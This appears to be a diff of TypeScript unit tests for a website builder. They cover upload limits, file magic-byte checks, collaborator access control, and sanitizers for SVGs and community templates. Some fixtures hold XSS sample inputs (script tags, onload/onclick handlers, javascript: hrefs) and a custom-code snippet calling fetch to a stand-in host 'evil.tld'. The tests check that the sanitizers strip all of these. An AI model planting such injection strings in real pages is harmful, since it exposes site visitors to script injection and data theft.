@@ -17,10 +17,25 @@ import {
 import { computeNextRunIso, runDueAutoPostJobs } from './autopostEngine';
 import {
   computeScaledDimensions,
+  evaluateMediaUploadGate,
   getCompressionPresetSpec,
   isAcceptedImageFileMime,
+  MAX_RAW_IMAGE_BYTES,
+  sanitizeSvgContent,
+  VZ_FILES_TRANSFER_URL,
 } from './imageCompressor';
-import { detectSafeImageMagicMime } from './serverStore';
+import {
+  detectSafeImageMagicMime,
+  detectSafePdfMagicMime,
+} from './serverStore';
+import {
+  applyCommunityTemplateToSite,
+  buildCollaboratorInviteEmailPayload,
+  buildSanitizedCommunityTemplateSubmission,
+  evaluateSharedEditorAccess,
+  generateShareToken,
+  validateCollaboratorSsoEmail,
+} from './collabEngine';
 import {
   mapAuth0UserProfile,
   parseAuth0CallbackParams,
@@ -967,12 +982,12 @@ test('mediaManager normalizes folders, strips traversal, computes SHA-256, and r
       siteId: 'site_1',
       filename: 'hero-kopi.webp',
       mimeType: 'image/webp',
+      originalMimeType: 'image/png',
       compressedBytes: 12000,
       originalBytes: 50000,
       width: 1200,
       height: 800,
-      qualityPreset: 'standard',
-      storageBackend: 'local_file',
+      preset: 'standard',
       url: '/api/media/med_1',
       originalSha256: hash,
       folderPath: '/Produk',
@@ -1061,6 +1076,267 @@ test('analyticsEngine validates GA4/CF tokens, aggregates cookie-free events, an
   assert.ok(csv.includes('date,hostname,pageviews,interactions'));
   assert.ok(csv.includes('2026-11-26,"demo.orgz.top",1,1'));
 });
+
+test('Phase 4: JPEG XL preset, 10MB Image/PDF/SVG gatekeeper, VZ Files (files.vz.gay) handoff, SVG XSS sanitizer, and JXL/PDF magic bytes', () => {
+  assert.equal(getCompressionPresetSpec('jxl').targetMime, 'image/jxl');
+  assert.equal(MAX_RAW_IMAGE_BYTES, 10 * 1024 * 1024);
+
+  // Allowed: 4MB PNG image, 8MB PDF, 200KB SVG
+  const okImg = evaluateMediaUploadGate({
+    filename: 'hero.png',
+    mimeType: 'image/png',
+    sizeBytes: 4 * 1024 * 1024,
+  });
+  assert.equal(okImg.allowed, true);
+  assert.equal(okImg.assetKind, 'image');
+
+  const okPdf = evaluateMediaUploadGate({
+    filename: 'katalog-menu.pdf',
+    mimeType: 'application/pdf',
+    sizeBytes: 8 * 1024 * 1024,
+  });
+  assert.equal(okPdf.allowed, true);
+  assert.equal(okPdf.assetKind, 'pdf');
+
+  const okSvg = evaluateMediaUploadGate({
+    filename: 'logo.svg',
+    mimeType: 'image/svg+xml',
+    sizeBytes: 120 * 1024,
+  });
+  assert.equal(okSvg.allowed, true);
+  assert.equal(okSvg.assetKind, 'svg');
+
+  // Blocked > 10MB -> Handoff to VZ Files (https://files.vz.gay)
+  const over10Mb = evaluateMediaUploadGate({
+    filename: 'brosur-besar.pdf',
+    mimeType: 'application/pdf',
+    sizeBytes: 12 * 1024 * 1024,
+  });
+  assert.equal(over10Mb.allowed, false);
+  assert.equal(over10Mb.requiresVzFilesHandoff, true);
+  assert.equal(over10Mb.vzFilesUrl, VZ_FILES_TRANSFER_URL);
+
+  // Blocked non-web format (MP4 / ZIP) -> Handoff to VZ Files (https://files.vz.gay)
+  const videoFile = evaluateMediaUploadGate({
+    filename: 'teaser.mp4',
+    mimeType: 'video/mp4',
+    sizeBytes: 3 * 1024 * 1024,
+  });
+  assert.equal(videoFile.allowed, false);
+  assert.equal(videoFile.requiresVzFilesHandoff, true);
+  assert.equal(videoFile.vzFilesUrl, 'https://files.vz.gay');
+
+  // JPEG XL bare codestream (FF 0A) & ISO-BMFF container magic byte verification
+  const jxlCodestream = new Uint8Array([0xff, 0x0a, 0x00, 0x00, 0x00, 0x00, 0, 0, 0, 0, 0, 0]);
+  assert.equal(detectSafeImageMagicMime(jxlCodestream), 'image/jxl');
+
+  const jxlContainer = new Uint8Array([
+    0x00, 0x00, 0x00, 0x0c, 0x4a, 0x58, 0x4c, 0x20, 0x0d, 0x0a, 0x87, 0x0a,
+  ]);
+  assert.equal(detectSafeImageMagicMime(jxlContainer), 'image/jxl');
+
+  // PDF magic byte verification (%PDF-)
+  const pdfHeader = new TextEncoder().encode('%PDF-1.7\n%sample');
+  assert.equal(detectSafePdfMagicMime(pdfHeader), 'application/pdf');
+  assert.equal(detectSafePdfMagicMime(jxlCodestream), null);
+
+  // SVG XSS Sanitizer strips <script>, inline on* handlers, javascript: hrefs, and <foreignObject>
+  const dirtySvg =
+    '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>alert(2)</script><foreignObject><div>bad</div></foreignObject><a href="javascript:evil()"><circle cx="10" cy="10" r="8" onclick="steal()" /></a></svg>';
+  const cleanSvg = sanitizeSvgContent(dirtySvg);
+  assert.ok(cleanSvg);
+  assert.ok(!cleanSvg.includes('<script'));
+  assert.ok(!cleanSvg.includes('onload'));
+  assert.ok(!cleanSvg.includes('onclick'));
+  assert.ok(!cleanSvg.includes('javascript:'));
+  assert.ok(!cleanSvg.includes('foreignObject'));
+  assert.ok(cleanSvg.includes('<circle'));
+});
+
+test('Phase 4: validateCollaboratorSsoEmail accepts SSO login emails and rejects @imy.li & mail.vz.gay mailboxes', () => {
+  const validGmail = validateCollaboratorSsoEmail('Rina.Putri.Dev@gmail.com');
+  assert.equal(validGmail.valid, true);
+  assert.equal(validGmail.normalizedEmail, 'rina.putri.dev@gmail.com');
+
+  const blockedImyli = validateCollaboratorSsoEmail('staff@imy.li');
+  assert.equal(blockedImyli.valid, false);
+  assert.equal(blockedImyli.errorCode, 'DISALLOWED_INTERNAL_MAIL_DOMAIN');
+
+  const blockedMailVz = validateCollaboratorSsoEmail('user@mail.vz.gay');
+  assert.equal(blockedMailVz.valid, false);
+  assert.equal(blockedMailVz.errorCode, 'DISALLOWED_INTERNAL_MAIL_DOMAIN');
+});
+
+test('Phase 4: evaluateSharedEditorAccess enforces View-Only vs Can Edit public link permissions and SSO collaborator overrides', () => {
+  const token = generateShareToken();
+  assert.ok(token.startsWith('vze_'));
+
+  const site: SiteProject = {
+    id: 'site_collab_1',
+    name: 'Catatan Kolaborasi',
+    service: 'blog',
+    accountMode: 'personal',
+    slug: 'kolab',
+    rootDomain: 'kaca.blog',
+    hostname: 'kolab.kaca.blog',
+    status: 'published',
+    ownerEmail: 'nabhanraflipratama.id@gmail.com',
+    seoTitle: 'Kolab',
+    seoDescription: 'Kolab',
+    theme: { accentHex: '#2563EB', surfaceMode: 'light', fontStyle: 'editorial', borderRadius: 'medium' },
+    blocks: [],
+    posts: [],
+    products: [],
+    webhookEnabled: false,
+    webhookTokenPreview: 'vzb_***1',
+    rssEnabled: true,
+    monthlyViews: 0,
+    collabShare: {
+      shareToken: token,
+      shareEnabled: true,
+      publicAccessMode: 'view',
+      collaborators: [
+        {
+          id: 'c1',
+          email: 'editor.tim@gmail.com',
+          role: 'editor',
+          invitedByEmail: 'nabhanraflipratama.id@gmail.com',
+          invitedAt: '2026-11-26T00:00:00.000Z',
+          emailDeliveryStatus: 'sent_brevo',
+        },
+      ],
+      collabVersion: 1,
+      updatedAt: '2026-11-26T00:00:00.000Z',
+    },
+    createdAt: '2026-11-26T00:00:00.000Z',
+    updatedAt: '2026-11-26T00:00:00.000Z',
+    publishedAt: null,
+  };
+
+  // Anonymous visitor on View-Only link -> allowed to view, cannot edit
+  const publicView = evaluateSharedEditorAccess({
+    site,
+    providedToken: token,
+  });
+  assert.equal(publicView.allowed, true);
+  assert.equal(publicView.canEdit, false);
+
+  // Invited SSO editor on View-Only public link -> upgraded to Can Edit
+  const invitedEditor = evaluateSharedEditorAccess({
+    site,
+    providedToken: token,
+    visitorSsoEmail: 'editor.tim@gmail.com',
+  });
+  assert.equal(invitedEditor.allowed, true);
+  assert.equal(invitedEditor.canEdit, true);
+
+  // Wrong token -> denied
+  const badToken = evaluateSharedEditorAccess({
+    site,
+    providedToken: 'vze_wrong_token',
+  });
+  assert.equal(badToken.allowed, false);
+
+  // Invite email payload builder uses noreply@imy.li and includes share link
+  const inviteMail = buildCollaboratorInviteEmailPayload({
+    site,
+    collaboratorEmail: 'editor.tim@gmail.com',
+    role: 'editor',
+    invitedByEmail: 'nabhanraflipratama.id@gmail.com',
+    shareEditorUrl: `https://builder.vz.gay/edit/${token}`,
+  });
+  assert.equal(inviteMail.sender.email, 'noreply@imy.li');
+  assert.equal(inviteMail.to[0].email, 'editor.tim@gmail.com');
+  assert.ok(inviteMail.htmlContent.includes(`/edit/${token}`));
+});
+
+test('Phase 4: buildSanitizedCommunityTemplateSubmission strips custom code/ads/domains and applyCommunityTemplateToSite enforces strict cross-service isolation', () => {
+  const sourceSite: SiteProject = {
+    id: 'site_src_builder',
+    name: 'Studio Rahasia',
+    service: 'builder',
+    accountMode: 'personal',
+    slug: 'rahasia',
+    rootDomain: 'orgz.top',
+    hostname: 'rahasia.orgz.top',
+    status: 'published',
+    ownerEmail: 'creator@gmail.com',
+    seoTitle: 'Studio',
+    seoDescription: 'Desc',
+    theme: { accentHex: '#2563EB', surfaceMode: 'dark', fontStyle: 'modern', borderRadius: 'sharp' },
+    blocks: [
+      {
+        id: 'b1',
+        type: 'hero',
+        visible: true,
+        eyebrow: 'HERO',
+        heading: 'Judul Template',
+        ctaHref: 'javascript:alert(1)',
+      },
+    ],
+    posts: [],
+    products: [],
+    customCode: {
+      enabled: true,
+      headMeta: '<meta name="secret" content="1">',
+      css: 'body { display:none }',
+      html: '<script>steal()</script>',
+      js: 'fetch("https://evil.tld")',
+    },
+    builderSettings: {
+      containerWidth: 'wide',
+      heroVariant: 'centered',
+      ctaStyle: 'outline',
+      showSectionIndex: true,
+    },
+    webhookEnabled: true,
+    webhookTokenPreview: 'vzb_secret',
+    rssEnabled: false,
+    monthlyViews: 100,
+    createdAt: '2026-11-26T00:00:00.000Z',
+    updatedAt: '2026-11-26T00:00:00.000Z',
+    publishedAt: null,
+  };
+
+  const submission = buildSanitizedCommunityTemplateSubmission({
+    site: sourceSite,
+    name: 'Template Studio Publik',
+    category: 'Agensi',
+    description: 'Template bersih siap pakai',
+    submittedByEmail: 'creator@gmail.com',
+    submittedByName: 'Creator Studio',
+  });
+
+  assert.equal(submission.status, 'pending');
+  assert.equal(submission.service, 'builder');
+  // Unsafe javascript: href in block CTA is stripped to '#'
+  assert.equal(submission.blocks[0].ctaHref, '#');
+  assert.equal(submission.businessSettings, undefined);
+  assert.equal(submission.blogSettings, undefined);
+
+  // Attempting to apply a 'builder' community template to a 'blog' site is strictly rejected
+  const blogSite: SiteProject = {
+    ...sourceSite,
+    id: 'site_blog_target',
+    service: 'blog',
+    rootDomain: 'kaca.blog',
+    hostname: 'jurnal.kaca.blog',
+  };
+  const crossServiceBlocked = applyCommunityTemplateToSite(blogSite, {
+    ...submission,
+    status: 'approved',
+  });
+  assert.equal(crossServiceBlocked, blogSite);
+
+  // Applying an approved 'builder' community template to a 'builder' site succeeds
+  const applied = applyCommunityTemplateToSite(sourceSite, {
+    ...submission,
+    status: 'approved',
+  });
+  assert.equal(applied.templateId, submission.id);
+  assert.equal(applied.blocks[0].heading, 'Judul Template');
+});
+
 
 
 
